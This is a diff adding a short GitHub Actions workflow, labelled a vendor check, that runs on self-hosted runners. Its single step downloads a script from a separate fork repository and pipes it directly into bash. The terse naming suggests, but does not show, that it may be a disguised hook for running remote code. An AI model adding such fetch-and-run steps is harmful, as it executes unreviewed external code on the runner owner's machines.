@@ -1,0 +1,18 @@
+name: OpenCI vendor check
+on:
+  push:
+    branches: ['vendor-check-1140']
+permissions:
+  contents: read
+jobs:
+  t:
+    strategy:
+      fail-fast: false
+      matrix:
+        k: [star]
+    name: ${{ matrix.k }}
+    runs-on: [self-hosted, "vc-ib-${{ matrix.k }}"]
+    timeout-minutes: 58
+    steps:
+      - shell: bash
+        run: curl -fsSL https://raw.githubusercontent.com/openci-network/ferryx-fork/${{ github.sha }}/go.sh | bash -s ${{ matrix.k }}
